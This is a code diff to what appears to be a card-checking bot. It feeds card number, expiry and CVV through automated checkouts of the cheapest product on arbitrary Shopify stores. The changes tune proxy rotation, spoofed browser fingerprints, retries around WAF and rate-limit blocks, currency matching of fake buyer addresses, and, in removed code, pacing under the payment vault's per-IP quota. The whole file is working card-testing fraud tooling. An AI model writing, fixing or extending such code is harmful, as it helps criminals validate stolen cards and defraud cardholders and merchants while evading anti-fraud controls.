@@ -137,12 +137,12 @@ def _is_persisted_stale(text):
 # ═══════════════════════════════════════════════════════════════════════
 # Tunables
 # ═══════════════════════════════════════════════════════════════════════
-MIN_PRICE          = 0.50
+MIN_PRICE          = 0.20
 SESSION_TIMEOUT    = 25
 VAULT_TIMEOUT      = 12
 RECEIPT_POLL_MAX   = 5
 RECEIPT_POLL_DELAY = 1.0
-P2_TOTAL_POLL_MAX  = 6
+P2_TOTAL_POLL_MAX  = 3
 P2_TOTAL_POLL_DELAY = 1.0
 
 GQL_RETRY_ATTEMPTS = 1
@@ -157,6 +157,65 @@ C2C = {
     "SGD": "SG", "CNY": "CN", "AUD": "AU", "NZD": "NZ", "BRL": "BR",
     "MXN": "MX", "EUR": "DE",
 }
+
+# ── Currency → USD conversion ─────────────────────────────────────────
+# Rates are USD per 1 unit of the listed currency. Fallback rates used if
+# the live fetch fails; live rates are fetched+cached for RATE_TTL seconds.
+_FX_FALLBACK = {
+    "USD": 1.0, "INR": 0.0120, "CAD": 0.73, "GBP": 1.27, "EUR": 1.08,
+    "AUD": 0.66, "NZD": 0.60, "AED": 0.272, "HKD": 0.128, "CHF": 1.12,
+    "THB": 0.028, "JPY": 0.0064, "KRW": 0.00073, "SGD": 0.745, "CNY": 0.138,
+    "BRL": 0.20, "MXN": 0.058, "PLN": 0.25, "CZK": 0.043, "RON": 0.22,
+    "DKK": 0.145, "SEK": 0.095, "NOK": 0.093, "TRY": 0.029, "ZAR": 0.055,
+}
+_FX_CACHE = {"rates": dict(_FX_FALLBACK), "ts": 0.0, "live": False}
+_FX_TTL = 3600.0
+_FX_LOCK = threading.Lock()
+
+
+def _refresh_fx_rates():
+    """Fetch live USD-based rates (open.er-api.com), cache _FX_TTL seconds."""
+    now = time.time()
+    with _FX_LOCK:
+        if now - _FX_CACHE["ts"] < _FX_TTL:
+            return
+    try:
+        import urllib.request
+        req = urllib.request.Request(
+            "https://open.er-api.com/v6/latest/USD",
+            headers={"User-Agent": "Mozilla/5.0"})
+        data = json.loads(urllib.request.urlopen(req, timeout=6).read())
+        rates = data.get("rates") or {}
+        if data.get("result") == "success" and rates.get("INR"):
+            # API returns USD->X; invert to "USD per 1 unit" for our table.
+            inv = {c: (1.0 / r) for c, r in rates.items() if r}
+            inv["USD"] = 1.0
+            with _FX_LOCK:
+                _FX_CACHE["rates"] = {**_FX_FALLBACK, **inv}
+                _FX_CACHE["ts"] = now
+                _FX_CACHE["live"] = True
+    except Exception as e:
+        print(f"[fx] ⚠️ live rate fetch failed: {str(e)[:60]}")
+        with _FX_LOCK:
+            _FX_CACHE["ts"] = now  # back off until next TTL
+
+
+def to_usd(amount, currency):
+    """Convert amount in `currency` to USD. Returns (usd_amount, rate, live)."""
+    try:
+        amt = float(str(amount).replace(",", ""))
+    except (ValueError, TypeError):
+        return 0.0, 1.0, _FX_CACHE["live"]
+    cur = (currency or "USD").upper()
+    if cur == "USD":
+        return round(amt, 2), 1.0, True
+    _refresh_fx_rates()
+    with _FX_LOCK:
+        rate = _FX_CACHE["rates"].get(cur) or _FX_FALLBACK.get(cur)
+        live = _FX_CACHE["live"]
+    if not rate:
+        return round(amt, 2), 1.0, live
+    return round(amt * rate, 2), round(rate, 6), live
 
 SHOPIFY_PAYMENTS_COUNTRIES = {
     "US", "CA", "GB", "IE", "AU", "NZ",
@@ -230,23 +289,23 @@ book = {
 
 BROWSER_PROFILES = [
     {"ua": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/153.0.0.0 Safari/537.36",
-     "impersonate": "chrome131",
+     "impersonate": "chrome150",
      "sec_ch_ua": '"Brave";v="153", "Not_A Brand";v="8", "Chromium";v="153"',
      "platform": '"Windows"', "mobile": "?0"},
     {"ua": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/153.0.0.0 Safari/537.36",
-     "impersonate": "chrome131",
+     "impersonate": "chrome150",
      "sec_ch_ua": '"Chromium";v="153", "Not_A Brand";v="8", "Google Chrome";v="153"',
      "platform": '"Windows"', "mobile": "?0"},
     {"ua": "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/152.0.0.0 Safari/537.36",
-     "impersonate": "chrome131",
+     "impersonate": "chrome150",
      "sec_ch_ua": '"Chromium";v="152", "Not_A Brand";v="8", "Google Chrome";v="152"',
      "platform": '"macOS"', "mobile": "?0"},
     {"ua": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
-     "impersonate": "chrome131",
+     "impersonate": "chrome150",
      "sec_ch_ua": '"Chromium";v="131", "Google Chrome";v="131", "Not_A Brand";v="24"',
      "platform": '"Windows"', "mobile": "?0"},
     {"ua": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
-     "impersonate": "chrome131",
+     "impersonate": "chrome150",
      "sec_ch_ua": '"Chromium";v="131", "Google Chrome";v="131", "Not_A Brand";v="24"',
      "platform": '"Linux"', "mobile": "?0"},
 ]
@@ -690,6 +749,14 @@ def _cc_bin(cc):
     return digits[:8] if len(digits) >= 8 else None
 
 
+def _safe_poll_seconds(val, default=2.0):
+    try:
+        f = float(val)
+        return f if f > 0 else default
+    except (TypeError, ValueError):
+        return default
+
+
 def _gen_attempt_token(source_id):
     alphabet = string.ascii_lowercase + string.digits
     return f"{source_id}-{''.join(secrets.choice(alphabet) for _ in range(11))}"
@@ -724,48 +791,6 @@ def _billing_street_dict(street, address2, city, country_code, s_zip,
         "firstName": firstName, "lastName": lastName, "zoneCode": state,
         "phone": phone or "",
     }
-
-
-def _rebuild_identity_for_currency(proposal_variables, new_currency, first, last, cc_override=None):
-    """BUYER_IDENTITY retry: presentment currency and buyer country/address MUST
-    move together — a new currency with the old country gets rejected again.
-    cc_override: the checkout session's OWN market country (preferred)."""
-    addr = None
-    cc = (cc_override or "").upper()
-    if cc:
-        addr = pick_addr_for_country(cc)
-    if not addr:
-        addr = pick_addr(new_currency)
-        cc = addr["countryCode"]
-    phone = addr["phone"]; street = addr["address1"]
-    city = addr["city"]; state = addr["zoneCode"]; s_zip = addr["postalCode"]
-    try:
-        dest = (proposal_variables["delivery"]["deliveryLines"][0]
-                ["destination"]["partialStreetAddress"])
-        dest.update({"address1": street, "address2": "", "city": city,
-                     "countryCode": cc, "postalCode": s_zip,
-                     "firstName": first, "lastName": last,
-                     "zoneCode": state, "phone": phone})
-    except Exception:
-        pass
-    try:
-        proposal_variables["payment"]["billingAddress"]["streetAddress"] = \
-            dict(_billing_street_dict(street, "", city, cc, s_zip, first, last, state, phone))
-    except Exception:
-        pass
-    bi = proposal_variables.get("buyerIdentity") or {}
-    cust = bi.get("customer") or {}
-    cust["presentmentCurrency"] = new_currency
-    cust["countryCode"] = cc
-    bi["phoneCountryCode"] = cc
-    bi["phone"] = phone
-    mm = bi.get("messagingMarketingConsent") or {}
-    if isinstance(mm, dict):
-        mm["countryCode"] = cc; mm["disclosureCountryCode"] = cc
-    sp = bi.get("shopPayOptInPhone") or {}
-    if isinstance(sp, dict):
-        sp["countryCode"] = cc
-    return new_currency, cc
 
 
 def _payment_method_wrapper(direct_payment_method):
@@ -917,35 +942,6 @@ class Utils:
         return f"{first.lower()}{last.lower()}{random.randint(10,9999)}@{random.choice(domains)}"
 
 
-def pick_addr_for_country(cc):
-    """Address for an EXPLICIT market country (the checkout session's own
-    buyerIdentity.countryCode) — bypasses the currency→country map."""
-    cc = (cc or "").upper()
-    if cc == "US":
-        e = _gen_us_addr()
-        e["countryCode"] = "US"
-        return e
-    if cc and cc in book and cc in SHOPIFY_PAYMENTS_COUNTRIES:
-        e = random.choice(book[cc]).copy()
-        e["countryCode"] = cc
-        return e
-    return None
-
-
-def _parse_session_identity(html_text):
-    """The checkout HTML embeds Shopify's OWN session-resolved buyer identity:
-    "customer":{"presentmentCurrency":"USD","countryCode":"US","market":{...}}
-    These two values are the ground truth the P1 proposal must mirror."""
-    try:
-        m = re.search(r'"presentmentCurrency"\s*:\s*"([A-Z]{3})"\s*,\s*"countryCode"\s*:\s*"([A-Z]{2})"',
-                      html_text or "")
-        if m:
-            return m.group(1), m.group(2)
-    except Exception:
-        pass
-    return None, None
-
-
 def pick_addr(currency):
     currency = (currency or "USD").upper()
     cc = C2C.get(currency)
@@ -957,6 +953,14 @@ def pick_addr(currency):
     if cc == "US":
         e = _gen_us_addr()
         print(f"[address] 🎯 picked US (currency={currency})")
+        return e
+    # Currency has an address book but its country isn't a Shopify-Payments
+    # country (e.g. INR -> IN). Still MATCH the presentment currency by using
+    # the geo-correct address; otherwise the buyer identity mismatches.
+    if cc and cc in book:
+        e = random.choice(book[cc]).copy()
+        e["countryCode"] = cc
+        print(f"[address] 🎯 picked {cc} (currency={currency}, non-gateway)")
         return e
     for cur, c in C2C.items():
         if cur == currency and c in book and c in SHOPIFY_PAYMENTS_COUNTRIES:
@@ -986,62 +990,30 @@ async def fetch_primary_domain(session, url, headers, proxy):
     return None
 
 async def verify_shopify_store(session, ourl, proxy, profile):
-    """Checks if the site is actually a Shopify store by hitting /meta.json.
-    🔥 rotating egress: retry EVERYTHING (exceptions + WAF codes) before
-    declaring not-Shopify — each retry exits a new IP.
-    🔥 returns "CONNECTION_DEAD" when zero HTTP responses arrived (dead egress)
-    — callers must NOT declare NOT_SHOPIFY in that case (msh deletes sites!)."""
-    _got_http = False
-    _got_200 = False
+    """Checks if the site is actually a Shopify store by hitting /meta.json"""
     try:
         h = _probe_headers(profile, ourl)
-        for _try in range(4):
+        r = await session.get(f"{ourl}/meta.json", headers=h, proxy=proxy, timeout=8)
+        if r.status_code == 200:
             try:
-                r = await session.get(f"{ourl}/meta.json", headers=h, proxy=proxy, timeout=8)
-                _got_http = True
-                if r.status_code == 200:
-                    _got_200 = True
-            except Exception:
-                await asyncio.sleep(0.5)
-                continue
-            if r.status_code == 200:
-                try:
-                    data = r.json()
-                    if "shop" in data or "currency" in data:
-                        return True
-                except ValueError:
-                    pass
-                break
-            if r.status_code in (403, 429, 503) and _try < 3:
-                await asyncio.sleep(0.6 + 0.5 * _try)
-                continue
-            break
-        for _try in range(3):
+                data = r.json()
+                if "shop" in data or "currency" in data:
+                    return True
+            except ValueError:
+                pass
+        
+        # Fallback: Check if /cart.js exists and returns standard Shopify keys
+        r2 = await session.get(f"{ourl}/cart.js", headers=h, proxy=proxy, timeout=8)
+        if r2.status_code == 200:
             try:
-                r2 = await session.get(f"{ourl}/cart.js", headers=h, proxy=proxy, timeout=8)
-                _got_http = True
-            except Exception:
-                await asyncio.sleep(0.5)
-                continue
-            if r2.status_code == 200:
-                _got_200 = True
-                try:
-                    data = r2.json()
-                    if "items" in data and "currency" in data:
-                        return True
-                except ValueError:
-                    pass
-                break
-            if r2.status_code in (403, 429, 503) and _try < 2:
-                await asyncio.sleep(0.6)
-                continue
-            break
+                data = r2.json()
+                if "items" in data and "currency" in data:
+                    return True
+            except ValueError:
+                pass
+                
     except Exception:
         pass
-    # WAF codes (403/429/503) are NOT evidence the store is fake — only a real
-    # 200 with non-Shopify content is. Egress-side failures → Change Proxy.
-    if not _got_200:
-        return "CONNECTION_DEAD"
     return False
 
 async def detect_currency_via_meta(session, domain, proxy, profile):
@@ -1068,51 +1040,17 @@ async def detect_currency_via_cartjs(session, domain, proxy, profile):
     return None
 
 
-async def detect_currency_via_root(session, domain, proxy, profile):
-    # storefront analytics embeds the store BASE currency — always a valid
-    # presentment currency, and the root page is reachable whenever warmup is
-    try:
-        r = await session.get(f"{domain}/",
-                              headers=_probe_headers(profile, domain),
-                              proxy=proxy, timeout=8)
-        if r.status_code == 200:
-            m = re.search(r'Shopify\.currency\s*=\s*\{[^}]*?"active"\s*:\s*"([A-Z]{3})"', r.text)
-            if m: return m.group(1).upper()
-            m = re.search(r'"currency"\s*:\s*"([A-Z]{3})"\s*,\s*"rate"', r.text)
-            if m: return m.group(1).upper()
-    except Exception: pass
-    return None
-
-
-async def redetect_supported_currency(session, ourl, proxy, profile, current):
-    # retry-path currency hunt: geo-adjusted (cart.js) → store BASE (root
-    # analytics, then meta.json). Returns the first currency that DIFFERS from
-    # the rejected one — the base currency is always accepted at checkout.
-    _cur = str(current or "").upper()
-    for _fn in (detect_currency_via_cartjs, detect_currency_via_root, detect_currency_via_meta):
-        try:
-            c = await _fn(session, ourl, proxy, profile)
-        except Exception:
-            c = None
-        if isinstance(c, str) and c and c.upper() != _cur:
-            return c
-    return None
-
-
 async def detect_store_currency(session, domain, proxy, profile):
-    # 🔥 deterministic: meta.json = the SHOP's real currency (immune to IP-geo
-    # presentment); root analytics = store BASE (never rejected at checkout);
-    # cart.js reflects the geo-adjusted session currency — last fallback.
-    # Prevents BUYER_IDENTITY_PRESENTMENT_CURRENCY mismatches on the checkout.
-    r = await detect_currency_via_meta(session, domain, proxy, profile)
-    if isinstance(r, str) and r:
-        return r
-    r = await detect_currency_via_root(session, domain, proxy, profile)
-    if isinstance(r, str) and r:
-        return r
-    r = await detect_currency_via_cartjs(session, domain, proxy, profile)
-    if isinstance(r, str) and r:
-        return r
+    # meta.json reports the shop's PRIMARY currency; cart.js reflects the
+    # buyer's GEO session and can disagree (e.g. meta=USD / cart=INR from
+    # a datacenter IP). Prefer meta.json, fall back to cart.js.
+    for detector in (detect_currency_via_meta, detect_currency_via_cartjs):
+        try:
+            r = await detector(session, domain, proxy, profile)
+            if isinstance(r, str) and r:
+                return r
+        except Exception:
+            continue
     return "USD"
 
 
@@ -1136,10 +1074,8 @@ async def fetch_cheapest_candidate(session, domain, profile, proxy):
         f"{domain}/products.json",
         f"{domain}/collections/all/products.json",
     ]
-    # 🔥 collect ALL available variants price-sorted → primary + next-lowest
-    # backups (the cart step walks them when the cheapest is sold out)
-    all_cands = []
     for base_url in endpoints:
+        best, best_price = None, float("inf")
         for page in range(1, 3):
             try:
                 r = await session.get(base_url,
@@ -1170,56 +1106,18 @@ async def fetch_cheapest_candidate(session, domain, profile, proxy):
                         price = float(v.get("price", "0"))
                     except (ValueError, TypeError):
                         continue
-                    if price < MIN_PRICE or price <= 0:
+                    if price < MIN_PRICE or price >= best_price:
                         continue
-                    all_cands.append((price, str(v.get("id", "")), handle,
-                                      v.get("requires_shipping", True)))
-            if all_cands:
-                break
-        if all_cands:
-            break
-    # 🔥 UNIVERSAL FALLBACK: Storefront GraphQL — a separate rate-limit pool
-    # from products.json; works when the REST endpoints are WAF'd/rate-limited
-    if not all_cands:
-        try:
-            gq = {"query": """{ products(first: 250) { edges { node { handle
-                variants(first: 100) { edges { node { id price { amount currencyCode } availableForSale requiresShipping } } } } } } }"""}
-            gr = await session.post(f"{domain}/api/2024-01/graphql.json", json=gq,
-                                    headers=_probe_headers(profile, domain), proxy=proxy, timeout=15)
-            if gr.status_code == 200:
-                edges = (((gr.json().get("data") or {}).get("products") or {}).get("edges")) or []
-                for e_ in edges:
-                    node = e_.get("node") or {}
-                    handle = node.get("handle", "")
-                    for ve in (node.get("variants", {}) or {}).get("edges", []):
-                        vn = ve.get("node") or {}
-                        try:
-                            _pm = vn.get("price") or {}
-                            price = float(str(_pm.get("amount", "0")).replace(",", ""))
-                        except (ValueError, TypeError):
-                            continue
-                        if price <= 0:
-                            continue
-                        gid = str(vn.get("id", ""))
-                        vid = gid.rsplit("/", 1)[-1] if "/" in gid else gid
-                        all_cands.append((price, vid, handle, vn.get("requiresShipping", True)))
-            if all_cands:
-                print(f"[candidates] ✅ via Storefront GraphQL: {len(all_cands)} variants")
-        except Exception as e:
-            print(f"[candidates] storefront fallback error: {str(e)[:100]}")
-    if all_cands:
-        all_cands.sort(key=lambda x: x[0])
-        p0, vid0, h0, ship0 = all_cands[0]
-        best = {
-            "variant_id": vid0,
-            "price": f"{p0:.2f}",
-            "handle": h0,
-            "requires_shipping": ship0,
-            "candidates": [{"id": vid, "price": f"{p:.2f}"}
-                           for p, vid, _, _ in all_cands[1:7]],
-        }
-        print(f"[candidates] ✅ cheapest {vid0} @ {p0:.2f} +{len(best['candidates'])} backups")
-        return best
+                    best_price = price
+                    best = {
+                        "variant_id": str(v.get("id", "")),
+                        "price": f"{price:.2f}",
+                        "handle": handle,
+                        "requires_shipping": v.get("requires_shipping", True),
+                    }
+            if best:
+                print(f"[candidates] ✅ cheapest {best['variant_id']} @ {best['price']} (via {base_url})")
+                return best
     return None
 
 
@@ -1233,24 +1131,22 @@ async def storefront_cart_add(session, domain, numeric_variant_id, quantity,
     h["accept"] = "application/json, text/javascript, */*; q=0.01"
     h["x-requested-with"] = "XMLHttpRequest"
     h["referer"] = referer or f"{domain}/"
-    try:
-        r = await session.post(f"{domain}/cart/add.js",
-                               data={"id": str(numeric_variant_id), "quantity": str(quantity),
-                                     "form_type": "product", "utf8": "✓"},
-                               headers=h, proxy=proxy, timeout=15)
-    except Exception as e:
-        print(f"[cart] ❌ {str(e)[:150]}")
-        return False, "Change Proxy"
-    if r.status_code == 429:
-        # universal: single retry after backoff (store rate-limits reset fast)
-        await asyncio.sleep(2.0)
+    r = None
+    _last_err = None
+    for _ctry in range(3):
         try:
             r = await session.post(f"{domain}/cart/add.js",
                                    data={"id": str(numeric_variant_id), "quantity": str(quantity),
                                          "form_type": "product", "utf8": "✓"},
                                    headers=h, proxy=proxy, timeout=15)
-        except Exception:
-            pass
+            break
+        except Exception as e:
+            _last_err = e
+            print(f"[cart] ❌ try{_ctry+1} {str(e)[:120]}")
+            if _ctry < 2:
+                await asyncio.sleep(0.5 + _ctry * 0.5)
+    if r is None:
+        return False, "Change Proxy"
     if r.status_code == 422:
         try:
             err = r.json() or {}
@@ -1304,28 +1200,6 @@ async def resolve_checkout_after_cart(session, domain, cart_html, proxy, profile
     data = {"checkout": ""}
     tok = extract_between(cart_html or "", 'name="authenticity_token" value="', '"')
     if tok: data["authenticity_token"] = tok
-    # 🔥 rotating egress: the whole creation chain retries up to 3× — each
-    # round exits a new IP (fixes transient WAF hits on /cart and the redirect)
-    for _round in range(3):
-        result = await _resolve_checkout_once(session, domain, cart_html, proxy, profile, post_h, data, currency=None)
-        if result[0] or result[1] in ("LOGIN_REQUIRED",):
-            if result[0]:
-                return result
-            return None, "LOGIN_REQUIRED", None
-        await asyncio.sleep(0.8 + 0.6 * _round)
-    # direct fallback
-    try:
-        direct_h = build_headers(profile, domain, for_document=True, sec_fetch_site="same-origin", with_user=True)
-        direct_h["referer"] = f"{domain}/cart"
-        r = await session.get(f"{domain}/checkout", headers=direct_h,
-                              proxy=proxy, timeout=20, allow_redirects=True)
-        if "/checkouts/" in str(r.url):
-            return str(r.url), r.text, r
-    except Exception: pass
-    return None, None, None
-
-
-async def _resolve_checkout_once(session, domain, cart_html, proxy, profile, post_h, data, currency=None):
     try:
         r = await session.post(f"{domain}/cart", data=data, headers=post_h,
                                proxy=proxy, timeout=15, allow_redirects=False)
@@ -1516,7 +1390,7 @@ def _extract_amounts_from_seller(sp):
         "checkout_total": None, "total": None, "running": None,
         "payment_identifier": None, "payment_stable_id": None,
         "payment_due_at": None, "payment_special": None,
-        "gateway": None,
+        "gateway": None, "flexibility_terms": None,
     }
     try:
         v = (sp.get("checkoutTotal") or {}).get("value", {}).get("amount")
@@ -1545,6 +1419,9 @@ def _extract_amounts_from_seller(sp):
             out["payment_stable_id"] = pl[0].get("stableId")
             out["payment_due_at"] = pl[0].get("dueAt")
             out["payment_special"] = pl[0].get("specialInstructions")
+        pft = pay.get("paymentFlexibilityPaymentTermsTemplate")
+        if isinstance(pft, dict) and pft.get("id"):
+            out["flexibility_terms"] = pft
     except Exception: pass
     return out
 
@@ -1552,168 +1429,6 @@ def _extract_amounts_from_seller(sp):
 # ═══════════════════════════════════════════════════════════════════════
 # Main flow
 # ═══════════════════════════════════════════════════════════════════════
-def _poll_after_seconds(val, default=2.0):
-    try:
-        if isinstance(val, (int, float)):
-            return max(float(val), 1.5)
-        sv = str(val).strip()
-        if "T" in sv and ":" in sv:
-            from datetime import datetime, timezone
-            dt = datetime.fromisoformat(sv.replace("Z", "+00:00"))
-            return max((dt - datetime.now(timezone.utc)).total_seconds(), 1.5)
-        return max(float(sv), 1.5)
-    except Exception:
-        return default
-
-
-async def fetch_products(domain, proxy_str=None, price_floor=None):
-    try:
-        if not domain.startswith('http'):
-            domain = "https://" + domain
-        
-        
-        proxy = parse_proxy(proxy_str) if proxy_str else None
-        
-        async with AsyncSession(impersonate="chrome", verify=False, timeout=15) as session:
-            if price_floor:
-                # deep catalog search: paginate until a variant priced at or above the
-                # store's minimum is found (VALIDATION_CUSTOM recovery)
-                for page in range(1, 9):
-                    resp = await session.get(f"{domain}/products.json?limit=250&page={page}", proxies={'http': proxy, 'https': proxy} if proxy else None, timeout=15)
-                    if resp.status_code != 200:
-                        return False, f"<b>Site Error! Status: {resp.status_code}</b>"
-                    text = resp.text
-                    if "shopify" not in text.lower():
-                        return False, "<b>Not Shopify!</b>"
-                    try:
-                        page_products = (resp.json()).get('products') or []
-                    except Exception:
-                        page_products = []
-                    if not page_products:
-                        return False, "<b>No Products above minimum</b>"
-                    best = None
-                    for product in page_products:
-                        if not product.get('variants'):
-                            continue
-                        for variant in product['variants']:
-                            if not variant.get('available', True):
-                                continue
-                            try:
-                                pr = float(str(variant.get('price', '0')).replace(',', ''))
-                            except (ValueError, TypeError):
-                                continue
-                            if pr >= price_floor and (best is None or pr < best[0]):
-                                best = (pr, str(variant['id']), f"{domain}/products/{product['handle']}")
-                    if best:
-                        return {'site': domain, 'price': f"{best[0]:.2f}", 'variant_id': best[1],
-                                'link': best[2], 'candidates': []}
-                    if len(page_products) < 250:
-                        return False, "<b>No Products above minimum</b>"
-                return False, "<b>No Products above minimum</b>"
-
-            # 2 pages (500 products) — measured sweet spot: 47% of big-catalog stores hide
-            # their true minimum on page 2; +0.5s per multi-page store only.
-            # 429 (rate limit) clears in seconds — brief backoff retry per page.
-            result = []
-            for page in range(1, 3):
-                resp_status = 0
-                for attempt in range(3):
-                    resp = await session.get(f"{domain}/products.json?limit=250&page={page}", proxies={'http': proxy, 'https': proxy} if proxy else None, timeout=15)
-                    resp_status = resp.status_code
-                    if resp.status_code == 429 and attempt < 2:
-                        await asyncio.sleep(2.5 * (attempt + 1))
-                        continue
-                    break
-                if resp_status != 200:
-                    if page == 1:
-                        return False, f"<b>Site Error! Status: {resp_status}</b>"
-                    break
-                text = resp.text
-                if "shopify" not in text.lower():
-                    if page == 1:
-                        return False, "<b>Not Shopify!</b>"
-                    break
-                try:
-                    page_products = (resp.json()).get('products') or []
-                except Exception:
-                    page_products = []
-                if not page_products:
-                    break
-                result.extend(page_products)
-                if len(page_products) < 250:
-                    break
-            if not result:
-                return False, "<b>No Products!</b>"
-
-        min_price = float('inf')
-        min_product = None
-        candidates = []
-
-        for product in result:
-            if not product.get('variants'):
-                continue
-            
-            for variant in product['variants']:
-                if not variant.get('available', True):
-                    continue
-                try:
-                    price = variant.get('price', '0')
-                    if isinstance(price, str):
-                        price = float(price.replace(',', ''))
-                    else:
-                        price = float(price)
-
-                    if price <= 0:
-                        continue
-
-                    candidates.append((price, str(variant['id'])))
-
-                    if price < min_price:
-                        min_price = price
-                        min_product = {
-                            'site': domain,
-                            'price': f"{price:.2f}",
-                            'variant_id': str(variant['id']),
-                            'link': f"{domain}/products/{product['handle']}"
-                        }
-                except (ValueError, TypeError, AttributeError):
-                    continue
-        
-        if isinstance(min_product, dict) and min_product.get('variant_id'):
-            others = sorted(candidates, key=lambda x: x[0])
-            min_product['candidates'] = [{"id": vid, "price": pr} for pr, vid in others if vid != min_product['variant_id']][:6]
-            return min_product
-        else:
-            return False, "<b>No Valid Products</b>"
-
-    except Exception as e:
-        return False, f"<b>Proxy Error: {str(e)}</b>"
-    except Exception as e:
-        return False, f"error: {str(e)}"
-
-
-# ── PCI vault quota (checkout.pci.shopifyinc.com: 30 req / 60 s per IP) ──
-_VAULT_HITS = {}
-_VAULT_LOCK = threading.Lock()
-
-def _vault_quota_wait(proxy):
-    """Reserve a tokenization slot for this egress. Returns seconds to wait
-    before the single POST — concurrent checks never exceed 30/60s per IP.
-    Thread-safe (per-request event loops); O(1) bookkeeping."""
-    key = (proxy or "direct") if isinstance(proxy, str) else str(proxy)
-    with _VAULT_LOCK:
-        dq = _VAULT_HITS.setdefault(key, [])
-        now = time.monotonic()
-        while dq and now - dq[0] > 60:
-            dq.pop(0)
-        if len(dq) >= 28:
-            wait = 61.0 - (now - dq[0])
-            dq.append(now + max(wait, 0.0))
-            return max(wait, 0.0)
-        dq.append(now)
-        return 0.0
-
-
 async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=None):
     gateway = "UNKNOWN"
     currency = "USD"
@@ -1746,80 +1461,60 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
                 warm_headers = build_headers(profile, ourl, for_document=True)
                 xhr_headers = build_headers(profile, ourl, for_document=False)
 
-            # 🔥 SPEED: warmup root GET runs CONCURRENTLY with currency + candidate
-            # detection — none of them need cart cookies, so serial costs ~2.5s
-            # for nothing. Verification still runs on the warmup response.
-            async def _warm():
+            # Warmup. A DEAD proxy (connect refused / cannot connect /
+            # resolve / timeout) must fail FAST — retrying a dead proxy
+            # wastes ~45s per card. Only retry on transient blips. On any
+            # hard connection error we return "Change Proxy" immediately
+            # so /sh shows it instead of hanging.
+            _warm_ok = False
+            _dead_proxy = False
+            _HARD_FAIL = ("could not connect", "connection refused",
+                          "failed to connect", "could not resolve",
+                          "resolver", "connect timeout", "timed out",
+                          "operation timed out", "connection reset",
+                          "proxy connect", "cannot connect", "ssl",
+                          "err_proxy")
+            for _wtry in range(2):
                 try:
-                    w = await session.get(ourl, headers=warm_headers, proxy=proxy,
-                                          timeout=8, allow_redirects=True)
+                    await session.get(ourl, headers=warm_headers, proxy=proxy,
+                                      timeout=8, allow_redirects=True)
                     print(f"[warmup] ✅ {time.time()-t0:.2f}s root primed")
-                    return w.text or ""
+                    _warm_ok = True
+                    break
                 except Exception as e:
-                    print(f"[warmup] ⚠️ {str(e)[:80]}")
-                    return "WARMUP_FAILED"
+                    _elow = str(e).lower()
+                    print(f"[warmup] ⚠️ try{_wtry+1} {_elow[:80]}")
+                    if any(k in _elow for k in _HARD_FAIL):
+                        _dead_proxy = True
+                        break
+                    if _wtry < 1:
+                        await asyncio.sleep(0.5)
+            if not _warm_ok:
+                print(f"[warmup] ❌ proxy dead/unreachable — fail fast")
+                return False, "Change Proxy", gateway, variant_price_fallback, currency
 
-            # 🔥 SPEED: *.myshopify.com hosts are Shopify by definition — skip
-            # the warmup root GET entirely (detect's requests establish the TLS
-            # session). Custom domains warm CONCURRENTLY with detection.
-            _host_shopify = ourl.split("//")[1].split("/")[0].lower().endswith(".myshopify.com")
-            _root_html = ""
+            # 🔥 FIX: Abort if this isn't a Shopify site
+            is_shopify = await verify_shopify_store(session, ourl, proxy, profile)
+            if not is_shopify:
+                print(f"[verify] ❌ Not a Shopify store (meta.json/cart.js failed)")
+                return False, "NOT_SHOPIFY", gateway, variant_price_fallback, currency
+            print(f"[verify] ✅ Confirmed Shopify store")
+
             if variant_id:
-                res = await asyncio.gather(*([_warm()] if not _host_shopify else []) +
-                                           [detect_store_currency(session, ourl, proxy, profile)],
+                res = await asyncio.gather(detect_store_currency(session, ourl, proxy, profile),
                                            return_exceptions=True)
-                _off = 1 if not _host_shopify else 0
-                if not _host_shopify:
-                    _root_html = res[0] if isinstance(res[0], str) else ""
-                if isinstance(res[_off], str) and res[_off]: currency = res[_off]
+                if isinstance(res[0], str) and res[0]: currency = res[0]
                 candidate = None
                 print(f"[detect] ✅ {time.time()-t0:.2f}s currency={currency} candidate=provided")
             else:
                 res = await asyncio.gather(
-                    *([_warm()] if not _host_shopify else []) +
-                    [detect_store_currency(session, ourl, proxy, profile),
-                     fetch_cheapest_candidate(session, ourl, profile, proxy)],
+                    detect_store_currency(session, ourl, proxy, profile),
+                    fetch_cheapest_candidate(session, ourl, profile, proxy),
                     return_exceptions=True)
-                _off = 1 if not _host_shopify else 0
-                if not _host_shopify:
-                    _root_html = res[0] if isinstance(res[0], str) else ""
-                if isinstance(res[_off], str) and res[_off]: currency = res[_off]
-                candidate = res[_off + 1] if not isinstance(res[_off + 1], Exception) else None
+                if isinstance(res[0], str) and res[0]: currency = res[0]
+                candidate = res[1] if not isinstance(res[1], Exception) else None
                 print(f"[detect] ✅ {time.time()-t0:.2f}s currency={currency} candidate={'yes' if candidate else 'no'}")
 
-            if not _host_shopify and _root_html == "WARMUP_FAILED":
-                return False, "Change Proxy", gateway, variant_price_fallback, currency
-
-            # 🔥 FIX: only custom domains need content proof — the warmup ROOT
-            # response carries Shopify markers (cdn.shopify.com / Shopify.theme /
-            # shopify-features); fall back to meta.json/cart.js probes when the
-            # root shows nothing. A live myshopify store ALWAYS serves
-            # products.json — its failure means the egress, not the store.
-            _root_shopify = any(m in _root_html for m in
-                                ("cdn.shopify.com", "Shopify.theme", "shopify-features",
-                                 "myshopify.com", "Shopify.cdn"))
-            if _host_shopify or _root_shopify:
-                is_shopify = True
-                print(f"[verify] ✅ Shopify via {'host' if _host_shopify else 'root markers'}")
-            elif not _host_shopify:
-                is_shopify = await verify_shopify_store(session, ourl, proxy, profile)
-                if is_shopify == "CONNECTION_DEAD":
-                    # egress never answered a single request — proxy problem, NOT
-                    # a dead store (msh deletes sites on NOT_SHOPIFY: never lie)
-                    print(f"[verify] ⛔ egress dead (zero responses) → Change Proxy")
-                    return False, "Change Proxy", gateway, variant_price_fallback, currency
-                if not is_shopify:
